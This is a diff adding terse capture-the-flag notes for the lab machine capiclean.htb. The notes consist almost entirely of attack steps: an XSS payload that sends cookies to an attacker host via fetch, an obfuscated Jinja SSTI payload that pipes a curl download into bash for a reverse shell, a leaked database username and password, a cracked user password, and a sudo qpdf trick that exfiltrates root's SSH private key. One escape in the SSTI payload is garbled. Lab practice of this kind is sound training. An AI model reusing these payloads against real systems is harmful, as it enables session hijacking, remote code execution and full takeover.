@@ -1,0 +1,27 @@
+http://capiclean.htb/
+<img src=x onerror=fetch("http://<your_ip>:port/"+document.cookie);>
+$ python3 -m http.server 80
+--> insert cookie into session
+http://capiclean.htb/dashboard
+
+POST /QRGenerator
+invoice_id=&form_type=scannable_invoice&qr_link=SSTI
+
+$ echo "" > revershell
+$ sudo python3 -m http.server
+
+Payload (qr_link):
+{{request|attr("application")|attr("\x5f\x5fglobals\x5f\x5f")|attr("\x5f\x5fgetitem\x5f\x5f")("\x5f\x5fbuiltins\x5f\x5f")|attr("\x5f\x5fgetitem\x5f\x5f")("\x5f\x5ömport\x5f\x5f")("os")|attr("popen")("curl IP:PORT/revshell | bash")|attr("read")()}}
+
+www-data$ cat app.py
+user: iclean
+pass: pxCsmnGLckUb
+data: capiclean
+www-data$ mysql -u iclean -p
+crackstaion.net
+consuela:simple and clean
+$ su consuela
+consuela$ sudo /usr/bin/qpdf --empty /tmp/rsa.txt --qdf --add-attachment /root/.ssh/id_rsa --
+
+--> id_rsa
+$ ssh -i id_rsa root@capiclean.htb
